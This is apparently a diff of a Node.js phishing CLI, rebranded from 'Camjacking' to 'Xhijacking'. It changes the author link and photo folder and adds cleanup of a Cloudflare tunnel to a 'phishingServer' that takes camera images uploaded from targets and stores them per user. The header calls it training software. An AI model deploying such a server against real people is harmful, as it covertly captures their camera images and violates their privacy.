@@ -1,11 +1,11 @@
 #!/usr/bin/env node
 /**
- * Camjacking - Camera Awareness & Security Training Toolkit (CLI)
+ * Xhijacking - Camera Awareness & Security Training Toolkit (CLI)
  * ---------------------------------------------------------------
  *
  * Author      : Karthikeyan (https://karthithehacker.com)
- * GitHub      : https://github.com/karthi-the-hacker/camjacking
- * Project     : camjacking - A CLI framework for camera security awareness, phishing simulation, and cybersecurity training labs.
+ * GitHub      : https://github.com/hajmalirfan/XHIJACKING
+ * Project     : xhijacking - A CLI framework for camera security awareness, phishing simulation, and cybersecurity training labs.
  *
  * License     : Open-source — strictly for educational, awareness, and authorized security training purposes ONLY.
  *
@@ -34,7 +34,7 @@ const { mainbanner } = require("./banner");
 
 
 
-function phishingServer(name,publicUrl,temp,servePath, port = 8080,rl,onReturnToMenu) {
+function phishingServer(name,publicUrl,temp,servePath, port = 8080,rl,onReturnToMenu, tunnelProcess = null) {
   const app = express();
   const storage = multer.memoryStorage();
   const upload = multer({ storage });
@@ -79,7 +79,7 @@ function phishingServer(name,publicUrl,temp,servePath, port = 8080,rl,onReturnTo
         return res.status(400).send("No image uploaded");
       }
 
-      const baseDir = pathLib.join(os.homedir(), "camjacking-photos", userUUID);
+      const baseDir = pathLib.join(os.homedir(), "xhijacking-photos", userUUID);
       fs.mkdirSync(baseDir, { recursive: true });
 
       const timestamp = Date.now();
@@ -127,6 +127,11 @@ function phishingServer(name,publicUrl,temp,servePath, port = 8080,rl,onReturnTo
 
   if (key === "x") {
     console.log("\n[!] Stopping server...");
+
+    if (tunnelProcess && !tunnelProcess.killed) {
+      tunnelProcess.kill("SIGINT");
+      console.log("[✓] Cloudflare tunnel stopped.");
+    }
 
     server.close(() => {
       console.log("[✓] Server stopped.\n");
